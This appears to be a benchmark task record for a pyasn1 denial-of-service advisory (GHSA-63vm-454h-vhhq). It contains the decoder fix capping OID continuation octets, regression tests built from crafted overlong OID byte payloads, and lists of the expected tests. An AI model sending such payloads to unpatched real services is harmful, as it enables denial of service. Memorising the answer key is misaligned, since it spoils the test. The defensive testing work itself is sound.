@@ -1,0 +1,644 @@
+{
+  "id": "GHSA-63vm-454h-vhhq",
+  "aliases": [
+    "CVE-2026-23490",
+    "PYSEC-2026-1810"
+  ],
+  "cwes": [
+    "CWE-400",
+    "CWE-770"
+  ],
+  "severity": "HIGH",
+  "package": "pyasn1",
+  "repo": {
+    "owner": "pyasn1",
+    "name": "pyasn1",
+    "url": "https://github.com/pyasn1/pyasn1"
+  },
+  "base_commit": "290060812b41bf1ed54d55707612cfd9132a2184",
+  "fix_commit": "be353d755f42ea36539b4f5053c652ddf56979a6",
+  "python_requires": ">=3.8",
+  "changed_source_files": [
+    "pyasn1/codec/ber/decoder.py"
+  ],
+  "changed_test_files": [
+    "tests/codec/ber/test_decoder.py"
+  ],
+  "source_patch": "diff --git a/pyasn1/codec/ber/decoder.py b/pyasn1/codec/ber/decoder.py\nindex 7e69ca1..853e837 100644\n--- a/pyasn1/codec/ber/decoder.py\n+++ b/pyasn1/codec/ber/decoder.py\n@@ -33,6 +33,10 @@ noValue = base.noValue\n \n SubstrateUnderrunError = error.SubstrateUnderrunError\n \n+# Maximum number of continuation octets (high-bit set) allowed per OID arc.\n+# 20 octets allows up to 140-bit integers, supporting UUID-based OIDs\n+MAX_OID_ARC_CONTINUATION_OCTETS = 20\n+\n \n class AbstractPayloadDecoder(object):\n     protoComponent = None\n@@ -427,7 +431,14 @@ class ObjectIdentifierPayloadDecoder(AbstractSimplePayloadDecoder):\n                 # Construct subid from a number of octets\n                 nextSubId = subId\n                 subId = 0\n+                continuationOctetCount = 0\n                 while nextSubId >= 128:\n+                    continuationOctetCount += 1\n+                    if continuationOctetCount > MAX_OID_ARC_CONTINUATION_OCTETS:\n+                        raise error.PyAsn1Error(\n+                            'OID arc exceeds maximum continuation octets limit (%d) '\n+                            'at position %d' % (MAX_OID_ARC_CONTINUATION_OCTETS, index)\n+                        )\n                     subId = (subId << 7) + (nextSubId & 0x7F)\n                     if index >= substrateLen:\n                         raise error.SubstrateUnderrunError(\n@@ -485,7 +496,14 @@ class RelativeOIDPayloadDecoder(AbstractSimplePayloadDecoder):\n                 # Construct subid from a number of octets\n                 nextSubId = subId\n                 subId = 0\n+                continuationOctetCount = 0\n                 while nextSubId >= 128:\n+                    continuationOctetCount += 1\n+                    if continuationOctetCount > MAX_OID_ARC_CONTINUATION_OCTETS:\n+                        raise error.PyAsn1Error(\n+                            'RELATIVE-OID arc exceeds maximum continuation octets limit (%d) '\n+                            'at position %d' % (MAX_OID_ARC_CONTINUATION_OCTETS, index)\n+                        )\n                     subId = (subId << 7) + (nextSubId & 0x7F)\n                     if index >= substrateLen:\n                         raise error.SubstrateUnderrunError(\n@@ -1915,7 +1933,7 @@ class StreamingDecoder(object):\n         :py:class:`~pyasn1.error.SubstrateUnderrunError` object indicating\n         insufficient BER/CER/DER serialization on input to fully recover ASN.1\n         objects from it.\n-        \n+\n         In the latter case the caller is advised to ensure some more data in\n         the input stream, then call the iterator again. The decoder will resume\n         the decoding process using the newly arrived data.\n",
+  "test_patch": "diff --git a/tests/codec/ber/test_decoder.py b/tests/codec/ber/test_decoder.py\nindex 11391f4..534479d 100644\n--- a/tests/codec/ber/test_decoder.py\n+++ b/tests/codec/ber/test_decoder.py\n@@ -449,6 +449,72 @@ class ObjectIdentifierDecoderTestCase(BaseTestCase):\n             bytes((0x06, 0x13, 0x88, 0x37, 0x83, 0xC6, 0xDF, 0xD4, 0xCC, 0xB3, 0xFF, 0xFF, 0xFE, 0xF0, 0xB8, 0xD6, 0xB8, 0xCB, 0xE2, 0xB6, 0x47))\n         ) == ((2, 999, 18446744073709551535184467440737095), b'')\n \n+    def testExcessiveContinuationOctets(self):\n+        \"\"\"Test that OID arcs with excessive continuation octets are rejected.\"\"\"\n+        # Create a payload with 25 continuation octets (exceeds 20 limit)\n+        # 0x81 bytes are continuation octets, 0x01 terminates\n+        malicious_payload = bytes([0x06, 26]) + bytes([0x81] * 25) + bytes([0x01])\n+        try:\n+            decoder.decode(malicious_payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, 'Excessive continuation octets tolerated'\n+\n+    def testMaxAllowedContinuationOctets(self):\n+        \"\"\"Test that OID arcs at the maximum continuation octets limit work.\"\"\"\n+        # Create a payload with exactly 20 continuation octets (at limit)\n+        # This should succeed\n+        payload = bytes([0x06, 21]) + bytes([0x81] * 20) + bytes([0x01])\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            assert 0, 'Valid OID with 20 continuation octets rejected'\n+\n+    def testOneOverContinuationLimit(self):\n+        \"\"\"Test boundary: 21 continuation octets (one over limit) is rejected.\"\"\"\n+        payload = bytes([0x06, 22]) + bytes([0x81] * 21) + bytes([0x01])\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, '21 continuation octets tolerated (should be rejected)'\n+\n+    def testExcessiveContinuationInSecondArc(self):\n+        \"\"\"Test that limit applies to subsequent arcs, not just the first.\"\"\"\n+        # First arc: valid simple byte (0x55 = 85, decodes to arc 2.5)\n+        # Second arc: excessive continuation octets\n+        payload = bytes([0x06, 27]) + bytes([0x55]) + bytes([0x81] * 25) + bytes([0x01])\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, 'Excessive continuation in second arc tolerated'\n+\n+    def testMultipleArcsAtLimit(self):\n+        \"\"\"Test multiple arcs each at the continuation limit work correctly.\"\"\"\n+        # Two arcs, each with 20 continuation octets (both at limit)\n+        arc1 = bytes([0x81] * 20) + bytes([0x01])  # 21 bytes\n+        arc2 = bytes([0x81] * 20) + bytes([0x01])  # 21 bytes\n+        payload = bytes([0x06, 42]) + arc1 + arc2\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            assert 0, 'Multiple valid arcs at limit rejected'\n+\n+    def testExcessiveContinuationWithMaxBytes(self):\n+        \"\"\"Test with 0xFF continuation bytes (maximum value, not just 0x81).\"\"\"\n+        # 0xFF bytes are also continuation octets (high bit set)\n+        malicious_payload = bytes([0x06, 26]) + bytes([0xFF] * 25) + bytes([0x01])\n+        try:\n+            decoder.decode(malicious_payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, 'Excessive 0xFF continuation octets tolerated'\n+\n \n class RelativeOIDDecoderTestCase(BaseTestCase):\n     def testOne(self):\n@@ -518,6 +584,70 @@ class RelativeOIDDecoderTestCase(BaseTestCase):\n             bytes((0x0D, 0x13, 0x88, 0x37, 0x83, 0xC6, 0xDF, 0xD4, 0xCC, 0xB3, 0xFF, 0xFF, 0xFE, 0xF0, 0xB8, 0xD6, 0xB8, 0xCB, 0xE2, 0xB6, 0x47))\n         ) == ((1079, 18446744073709551535184467440737095), b'')\n \n+    def testExcessiveContinuationOctets(self):\n+        \"\"\"Test that RELATIVE-OID arcs with excessive continuation octets are rejected.\"\"\"\n+        # Create a payload with 25 continuation octets (exceeds 20 limit)\n+        malicious_payload = bytes([0x0D, 26]) + bytes([0x81] * 25) + bytes([0x01])\n+        try:\n+            decoder.decode(malicious_payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, 'Excessive continuation octets tolerated'\n+\n+    def testMaxAllowedContinuationOctets(self):\n+        \"\"\"Test that RELATIVE-OID arcs at the maximum continuation octets limit work.\"\"\"\n+        # Create a payload with exactly 20 continuation octets (at limit)\n+        payload = bytes([0x0D, 21]) + bytes([0x81] * 20) + bytes([0x01])\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            assert 0, 'Valid RELATIVE-OID with 20 continuation octets rejected'\n+\n+    def testOneOverContinuationLimit(self):\n+        \"\"\"Test boundary: 21 continuation octets (one over limit) is rejected.\"\"\"\n+        payload = bytes([0x0D, 22]) + bytes([0x81] * 21) + bytes([0x01])\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, '21 continuation octets tolerated (should be rejected)'\n+\n+    def testExcessiveContinuationInSecondArc(self):\n+        \"\"\"Test that limit applies to subsequent arcs, not just the first.\"\"\"\n+        # First arc: valid simple byte\n+        # Second arc: excessive continuation octets\n+        payload = bytes([0x0D, 27]) + bytes([0x55]) + bytes([0x81] * 25) + bytes([0x01])\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, 'Excessive continuation in second arc tolerated'\n+\n+    def testMultipleArcsAtLimit(self):\n+        \"\"\"Test multiple arcs each at the continuation limit work correctly.\"\"\"\n+        # Two arcs, each with 20 continuation octets (both at limit)\n+        arc1 = bytes([0x81] * 20) + bytes([0x01])  # 21 bytes\n+        arc2 = bytes([0x81] * 20) + bytes([0x01])  # 21 bytes\n+        payload = bytes([0x0D, 42]) + arc1 + arc2\n+        try:\n+            decoder.decode(payload)\n+        except error.PyAsn1Error:\n+            assert 0, 'Multiple valid arcs at limit rejected'\n+\n+    def testExcessiveContinuationWithMaxBytes(self):\n+        \"\"\"Test with 0xFF continuation bytes (maximum value, not just 0x81).\"\"\"\n+        # 0xFF bytes are also continuation octets (high bit set)\n+        malicious_payload = bytes([0x0D, 26]) + bytes([0xFF] * 25) + bytes([0x01])\n+        try:\n+            decoder.decode(malicious_payload)\n+        except error.PyAsn1Error:\n+            pass\n+        else:\n+            assert 0, 'Excessive 0xFF continuation octets tolerated'\n+\n \n class RealDecoderTestCase(BaseTestCase):\n     def testChar(self):\n",
+  "summary": "pyasn1 has a DoS vulnerability in decoder",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `pyasn1` has a security vulnerability (CWE-400, CWE-770). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testExcessiveContinuationInSecondArc",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testExcessiveContinuationOctets",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testExcessiveContinuationWithMaxBytes",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testOneOverContinuationLimit",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testExcessiveContinuationInSecondArc",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testExcessiveContinuationOctets",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testExcessiveContinuationWithMaxBytes",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testOneOverContinuationLimit"
+  ],
+  "p2p_tests": [
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testByUntagged",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testByUntaggedIndefMode",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testByUntaggedSubst",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testByUntaggedSubstV04",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testTaggedEx",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testTaggedExIndefMode",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testTaggedExSubst",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testTaggedExSubstV04",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testTaggedIm",
+    "tests.codec.ber.test_decoder.AnyDecoderTestCase::testTaggedImIndefMode",
+    "tests.codec.ber.test_decoder.BMPStringDecoderTestCase::testDecoder",
+    "tests.codec.ber.test_decoder.BinaryFileTestCase::testInvalidFileContent",
+    "tests.codec.ber.test_decoder.BinaryFileTestCase::testMoreObjects",
+    "tests.codec.ber.test_decoder.BinaryFileTestCase::testOneObject",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testDefModeChunkedSubst",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testDefModeChunkedSubstV04",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testIndefModeChunkedSubst",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testIndefModeChunkedSubstV04",
+    "tests.codec.ber.test_decoder.BitStringDecoderTestCase::testTypeChecking",
+    "tests.codec.ber.test_decoder.BooleanDecoderTestCase::testExtraTrue",
+    "tests.codec.ber.test_decoder.BooleanDecoderTestCase::testFalse",
+    "tests.codec.ber.test_decoder.BooleanDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.BooleanDecoderTestCase::testTrue",
+    "tests.codec.ber.test_decoder.BooleanDecoderTestCase::testTrueNeg",
+    "tests.codec.ber.test_decoder.BytearrayTestCase::testRead",
+    "tests.codec.ber.test_decoder.BytesIOTestCase::testRead",
+    "tests.codec.ber.test_decoder.ChoiceDecoderTestCase::testBySpec",
+    "tests.codec.ber.test_decoder.ChoiceDecoderTestCase::testExplicitTag",
+    "tests.codec.ber.test_decoder.ChoiceDecoderTestCase::testExplicitTagUndefLength",
+    "tests.codec.ber.test_decoder.ChoiceDecoderTestCase::testUndefLength",
+    "tests.codec.ber.test_decoder.ChoiceDecoderTestCase::testWithoutSpec",
+    "tests.codec.ber.test_decoder.CompressedFilesTestCase::testGzip",
+    "tests.codec.ber.test_decoder.CompressedFilesTestCase::testZipfile",
+    "tests.codec.ber.test_decoder.CompressedFilesTestCase::testZipfileMany",
+    "tests.codec.ber.test_decoder.DecoderCacheTestCase::testCache",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testDefiniteNoEoo",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testExpectedEoo",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testIndefiniteEoo",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testNoConstructedEoo",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testNoEooData",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testNoLongFormEoo",
+    "tests.codec.ber.test_decoder.EndOfOctetsTestCase::testUnexpectedEoo",
+    "tests.codec.ber.test_decoder.ErrorOnDecodingTestCase::testErrorCondition",
+    "tests.codec.ber.test_decoder.ErrorOnDecodingTestCase::testRawDump",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testDefModeSubst",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testDefModeSubstV04",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testIndefModeSubst",
+    "tests.codec.ber.test_decoder.ExpTaggedOctetStringDecoderTestCase::testIndefModeSubstV04",
+    "tests.codec.ber.test_decoder.ExpTaggedSequenceOfDecoderTestCase::testWithSchema",
+    "tests.codec.ber.test_decoder.ExpTaggedSequenceOfDecoderTestCase::testWithoutSchema",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testMinusOne",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testNegInt",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testNegLong",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testPosInt",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testPosLong",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testSpec",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testZero",
+    "tests.codec.ber.test_decoder.IntegerDecoderTestCase::testZeroLong",
+    "tests.codec.ber.test_decoder.LargeTagDecoderTestCase::testLargeTag",
+    "tests.codec.ber.test_decoder.LargeTagDecoderTestCase::testLongTag",
+    "tests.codec.ber.test_decoder.LargeTagDecoderTestCase::testTagsEquivalence",
+    "tests.codec.ber.test_decoder.MemoryviewTestCase::testRead",
+    "tests.codec.ber.test_decoder.NonStreamingCompatibilityTestCase::testPartialDecodeWithCustomSubstrateFun",
+    "tests.codec.ber.test_decoder.NonStreamingCompatibilityTestCase::testPartialDecodeWithDefaultSubstrateFun",
+    "tests.codec.ber.test_decoder.NonStreamingCompatibilityTestCase::testPropagateUserException",
+    "tests.codec.ber.test_decoder.NonStringDecoderTestCase::testAny",
+    "tests.codec.ber.test_decoder.NonStringDecoderTestCase::testOctetString",
+    "tests.codec.ber.test_decoder.NullDecoderTestCase::testNull",
+    "tests.codec.ber.test_decoder.NullDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge1",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge2",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge3",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge4",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge5",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge6",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge7",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge8",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testEdge9",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testIndefiniteLength",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testLarge1",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testLarge2",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testLeading0x80Case1",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testLeading0x80Case2",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testLeading0x80Case3",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testLeading0x80Case4",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testMaxAllowedContinuationOctets",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testMultipleArcsAtLimit",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testNonLeading0x80",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testOne",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testReservedLength",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.ObjectIdentifierDecoderTestCase::testZeroLength",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testDefModeChunkedSubst",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testDefModeChunkedSubstV04",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testIndefModeChunkedSubst",
+    "tests.codec.ber.test_decoder.OctetStringDecoderTestCase::testIndefModeChunkedSubstV04",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testBin1",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testBin2",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testBin3",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testBin4",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testBin5",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testChar",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testEmpty",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testMinusInf",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testPlusInf",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testShortEncoding",
+    "tests.codec.ber.test_decoder.RealDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testIndefiniteLength",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testLarge",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testLeading0x80",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testMaxAllowedContinuationOctets",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testMultipleArcsAtLimit",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testNonLeading0x80",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testOne",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testReservedLength",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testThree",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testTwo",
+    "tests.codec.ber.test_decoder.RelativeOIDDecoderTestCase::testZeroLength",
+    "tests.codec.ber.test_decoder.RestartableDecoderTestCase::testPartialReadingFromNonBlockingStream",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedDefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedDefModeSubst",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedDefModeSubstV04",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedIndefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedIndefModeSubst",
+    "tests.codec.ber.test_decoder.SequenceDecoderTestCase::testWithOptionalAndDefaultedIndefModeSubstV04",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithExplicitlyTaggedOpenTypesTestCase::testDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithExplicitlyTaggedOpenTypesTestCase::testDecodeOpenTypesUnknownId",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithExplicitlyTaggedSetOfOpenTypesTestCase::testDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithExplicitlyTaggedSetOfOpenTypesTestCase::testDecodeOpenTypesUnknownId",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithImplicitlyTaggedOpenTypesTestCase::testDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithImplicitlyTaggedOpenTypesTestCase::testDecodeOpenTypesUnknownId",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithImplicitlyTaggedSetOfOpenTypesTestCase::testDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithImplicitlyTaggedSetOfOpenTypesTestCase::testDecodeOpenTypesUnknownId",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithDefaultedDefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithDefaultedDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithDefaultedIndefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithDefaultedIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionaIndefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalAndDefaultedDefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalAndDefaultedDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalAndDefaultedIndefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalAndDefaultedIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalDefMode",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithSchemaTestCase::testWithOptionalIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUnaggedSetOfOpenTypesTestCase::testDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUnaggedSetOfOpenTypesTestCase::testDecodeOpenTypesChoiceTwo",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUnaggedSetOfOpenTypesTestCase::testDecodeOpenTypesUnknownId",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUnaggedSetOfOpenTypesTestCase::testDecodeOpenTypesUnknownType",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUnaggedSetOfOpenTypesTestCase::testDontDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUnaggedSetOfOpenTypesTestCase::testDontDecodeOpenTypesChoiceTwo",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUntaggedOpenTypesTestCase::testDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUntaggedOpenTypesTestCase::testDecodeOpenTypesChoiceTwo",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUntaggedOpenTypesTestCase::testDecodeOpenTypesUnknownId",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUntaggedOpenTypesTestCase::testDecodeOpenTypesUnknownType",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUntaggedOpenTypesTestCase::testDontDecodeOpenTypesChoiceOne",
+    "tests.codec.ber.test_decoder.SequenceDecoderWithUntaggedOpenTypesTestCase::testDontDecodeOpenTypesChoiceTwo",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderTestCase::testSchemalessDecoder",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderWithSchemaTestCase::testDefMode",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderWithSchemaTestCase::testDefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderWithSchemaTestCase::testIndefMode",
+    "tests.codec.ber.test_decoder.SequenceOfDecoderWithSchemaTestCase::testIndefModeChunked",
+    "tests.codec.ber.test_decoder.SequenceOfWithExpTaggedOctetStringDecoder::testDefModeNoComponent",
+    "tests.codec.ber.test_decoder.SequenceOfWithExpTaggedOctetStringDecoder::testDefModeSchema",
+    "tests.codec.ber.test_decoder.SequenceOfWithExpTaggedOctetStringDecoder::testDefModeSchemaless",
+    "tests.codec.ber.test_decoder.SequenceOfWithExpTaggedOctetStringDecoder::testIndefModeNoComponent",
+    "tests.codec.ber.test_decoder.SequenceOfWithExpTaggedOctetStringDecoder::testIndefModeSchema",
+    "tests.codec.ber.test_decoder.SequenceOfWithExpTaggedOctetStringDecoder::testIndefModeSchemaless",
+    "tests.codec.ber.test_decoder.SequenceWithExpTaggedOctetStringDecoder::testDefModeNoComponent",
+    "tests.codec.ber.test_decoder.SequenceWithExpTaggedOctetStringDecoder::testDefModeSchema",
+    "tests.codec.ber.test_decoder.SequenceWithExpTaggedOctetStringDecoder::testDefModeSchemaless",
+    "tests.codec.ber.test_decoder.SequenceWithExpTaggedOctetStringDecoder::testIndefModeNoComponent",
+    "tests.codec.ber.test_decoder.SequenceWithExpTaggedOctetStringDecoder::testIndefModeSchema",
+    "tests.codec.ber.test_decoder.SequenceWithExpTaggedOctetStringDecoder::testIndefModeSchemaless",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testTagFormat",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedDefMode",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedDefModeChunked",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedDefModeSubst",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedDefModeSubstV04",
+    "tests.codec.ber.test_decoder.SetDecoderTestCase::testWithOptionalAndDefaultedIndefMode",
